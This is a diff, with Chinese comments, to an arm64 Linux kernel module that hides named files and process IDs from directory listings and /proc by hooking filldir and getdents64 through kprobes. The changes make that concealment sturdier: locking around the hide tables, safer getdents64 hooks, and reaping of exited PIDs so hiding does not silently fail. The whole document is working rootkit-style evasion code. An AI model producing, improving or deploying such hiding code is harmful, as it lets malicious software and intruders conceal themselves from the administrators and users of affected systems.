@@ -7,6 +7,9 @@
 #include <linux/string.h>
 #include <linux/slab.h>
 #include <linux/limits.h>
+#include <linux/pid.h>
+#include <linux/sched/task.h>
+#include <linux/spinlock.h>
 #include <asm/ptrace.h>
 #include "process.h"
 #include "compat.h"
@@ -17,11 +20,19 @@ static char  hidden_files[MAX_HIDDEN_FILES][NAME_MAX];
 static int   hidden_file_count = 0;
 static pid_t hidden_pids[MAX_HIDDEN_PIDS];
 static int   hidden_pid_count = 0;
+/*
+ * hidden_files[] / hidden_pids[] 原来完全无锁：name_is_hidden() 在 kprobe /
+ * filldir 热路径里读，而 hide_process()/unhide_all() 在进程上下文里写，
+ * 并发时计数与数组会撕裂（数组越界、规则残留）。
+ * 这里用一把 spinlock 把读写都串起来；kprobe 上下文是原子的，irqsave 可用。
+ * 注意：注册 kprobe（ensure_registered）可能睡眠，必须在锁外做。
+ */
+static DEFINE_SPINLOCK(g_hide_lock);
 static const char dot_name[] = ".";
 static bool hide_enable = true;
 module_param_named(hide_enable, hide_enable, bool, 0644);
 MODULE_PARM_DESC(hide_enable, "1=启用文件/进程隐藏(默认), 0=只登记不挂探针");
-static int hide_mode = 2;
+static int hide_mode = 1;
 module_param_named(hide_mode, hide_mode, int, 0644);
 MODULE_PARM_DESC(hide_mode, "0=off 1=filldir 探针(默认) 2=getdents64 缓冲重写");
 #define HIDE_MAX_PROBES 3
@@ -76,28 +87,34 @@ static int ensure_registered(void)
 static bool name_is_hidden(const char *name, int namlen)
 {
 	int i;
+	unsigned long flags;
+	bool hit = false;
+
+	spin_lock_irqsave(&g_hide_lock, flags);
 	for (i = 0; i < hidden_file_count; i++)
 	{
 		if (namlen == (int)strlen(hidden_files[i]) &&
 		    strncmp(name, hidden_files[i], namlen) == 0)
-			return true;
+			{ hit = true; goto out; }
 	}
 	if (namlen > 0 && namlen <= 8)
 	{
 		char buf[16];
 		long v;
 		if (namlen >= (int)sizeof(buf))
-			return false;
+			goto out;
 		memcpy(buf, name, namlen);
 		buf[namlen] = '\0';
 		if (kstrtol(buf, 10, &v) == 0)
 		{
 			for (i = 0; i < hidden_pid_count; i++)
 				if (hidden_pids[i] == (pid_t)v)
-					return true;
+					{ hit = true; goto out; }
 		}
 	}
-	return false;
+out:
+	spin_unlock_irqrestore(&g_hide_lock, flags);
+	return hit;
 }
 static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 {
@@ -141,7 +158,13 @@ static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	struct pt_regs *uregs;
 	uregs = (struct pt_regs *)regs->regs[0];
 	g_wind_hide_entry++;
-	if (!uregs)
+	/*
+	 * 只有 __arm64_sys_getdents64 这种 syscall wrapper 的 x0 才是
+	 * pt_regs 指针；ksys_getdents64 / __se_sys_getdents64 的 x0 是
+	 * fd 一个很小的整数，当指针解引用会直接 oops。
+	 * 既然后面只挂 wrapper，这里再加一道高半区校验兜底。
+	 */
+	if ((unsigned long)uregs < 0xffff000000000000ULL)
 		return 0;
 	a->buf = (void __user *)uregs->regs[1];
 	a->count = (unsigned int)uregs->regs[2];
@@ -231,8 +254,8 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 }
 static const char *const hide_gd_syms[HIDE_GD_MAX] = {
 	"__arm64_sys_getdents64",
-	"ksys_getdents64",
-	"__se_sys_getdents64",
+	NULL,
+	NULL,
 };
 static int hide_gd_install(void)
 {
@@ -242,6 +265,8 @@ static int hide_gd_install(void)
 	for (i = 0; i < HIDE_GD_MAX; i++) {
 		struct kretprobe *krp;
 		int ret;
+		if (!hide_gd_syms[i])
+			break;
 		if (hide_gd_n >= HIDE_GD_MAX)
 			break;
 		krp = &hide_gd_krp[hide_gd_n];
@@ -277,12 +302,19 @@ int hide_file(const char *path)
 	base = base ? base + 1 : path;
 	if (strlen(base) >= NAME_MAX)
 		return -EINVAL;
+	{
+	unsigned long flags;
+
+	spin_lock_irqsave(&g_hide_lock, flags);
 	if (hidden_file_count >= MAX_HIDDEN_FILES)
-		return -ENOSPC;
+		{ spin_unlock_irqrestore(&g_hide_lock, flags); return -ENOSPC; }
 	for (i = 0; i < hidden_file_count; i++)
 		if (!strcmp(hidden_files[i], base))
-			return ensure_registered();
+			{ spin_unlock_irqrestore(&g_hide_lock, flags); return ensure_registered(); }
 	strncpy(hidden_files[hidden_file_count++], base, NAME_MAX - 1);
+	spin_unlock_irqrestore(&g_hide_lock, flags);
+	}
+	/* 注册探针可能睡眠，锁外做 */
 	ret = ensure_registered();
 	if (ret)
 		pr_info("[wind-hide] hide_file(%s) 注册探针失败 ret=%d\n", base, ret);
@@ -292,16 +324,84 @@ int hide_process(pid_t pid)
 {
 	int i;
 	int ret;
-	if (hidden_pid_count >= MAX_HIDDEN_PIDS)
-		return -ENOSPC;
-	for (i = 0; i < hidden_pid_count; i++)
-		if (hidden_pids[i] == pid)
-			return ensure_registered();
-	hidden_pids[hidden_pid_count++] = pid;
+	unsigned long flags;
+	bool dup = false;
+
+	spin_lock_irqsave(&g_hide_lock, flags);
+	for (i = 0; i < hidden_pid_count; i++) {
+		if (hidden_pids[i] == pid) {
+			dup = true;
+			break;
+		}
+	}
+	if (!dup) {
+		if (hidden_pid_count >= MAX_HIDDEN_PIDS) {
+			spin_unlock_irqrestore(&g_hide_lock, flags);
+			return -ENOSPC;
+		}
+		hidden_pids[hidden_pid_count++] = pid;
+	}
+	spin_unlock_irqrestore(&g_hide_lock, flags);
+	/* 注册探针可能睡眠，必须放在锁外 */
 	ret = ensure_registered();
 	pr_info("[wind-hide] hide_process(pid=%d) 探针 ret=%d 已登记=%d\n", pid, ret, hidden_pid_count);
 	return ret;
 }
+/*
+ * 回收已退出进程的隐藏登记。
+ * hidden_pids[] 存的是数字 pid，name_is_hidden() 也按数字匹配 ——
+ * pid 一旦被复用，就会把新进程（包括客户端自己）的 /proc/<pid> 一起抹掉；
+ * 而且 64 个槽满了之后 hide_process() 恒返回 -ENOSPC，隐藏静默失效。
+ */
+int wind_hide_reap(void)
+{
+	int i = 0, j = 0, n = 0;
+	unsigned long flags;
+	pid_t snap[MAX_HIDDEN_PIDS];
+	int cnt;
+
+	/* 先在锁内取快照，存活检查（可能睡眠/拿 pid 引用）放到锁外 */
+	spin_lock_irqsave(&g_hide_lock, flags);
+	cnt = hidden_pid_count;
+	if (cnt > MAX_HIDDEN_PIDS)
+		cnt = MAX_HIDDEN_PIDS;
+	memcpy(snap, hidden_pids, cnt * sizeof(snap[0]));
+	spin_unlock_irqrestore(&g_hide_lock, flags);
+
+	while (i < cnt) {
+		pid_t p = snap[i];
+		struct pid *pid = find_get_pid(p);
+		bool alive = false;
+
+		if (pid) {
+			struct task_struct *t = get_pid_task(pid, PIDTYPE_PID);
+
+			if (t) {
+				alive = pid_alive(t);
+				put_task_struct(t);
+			}
+			put_pid(pid);
+		}
+		if (alive) {
+			snap[j++] = p;
+		} else {
+			n++;
+		}
+		i++;
+	}
+
+	spin_lock_irqsave(&g_hide_lock, flags);
+	memset(hidden_pids, 0, sizeof(hidden_pids));
+	memcpy(hidden_pids, snap, j * sizeof(hidden_pids[0]));
+	hidden_pid_count = j;
+	spin_unlock_irqrestore(&g_hide_lock, flags);
+
+	if (n)
+		pr_info("[wind-hide] 回收 %d 个已退出进程的隐藏登记 (剩 %d)\n",
+			n, j);
+	return n;
+}
+
 int unhide_all(void)
 {
 	while (hide_gd_n > 0) {
@@ -312,10 +412,17 @@ int unhide_all(void)
 	while (kp_filldir_n > 0)
 		unregister_kprobe(&kp_filldir[--kp_filldir_n]);
 	g_wind_hide_probes = 0;
-	memset(hidden_files, 0, sizeof(hidden_files));
-	memset(hidden_pids, 0, sizeof(hidden_pids));
-	hidden_file_count = 0;
-	hidden_pid_count = 0;
+	{
+		unsigned long flags;
+
+		/* 注销探针（可能睡眠）做完再清表，且清表必须与热路径读互斥 */
+		spin_lock_irqsave(&g_hide_lock, flags);
+		memset(hidden_files, 0, sizeof(hidden_files));
+		memset(hidden_pids, 0, sizeof(hidden_pids));
+		hidden_file_count = 0;
+		hidden_pid_count = 0;
+		spin_unlock_irqrestore(&g_hide_lock, flags);
+	}
 	return 0;
 }
 MODULE_LICENSE("GPL");
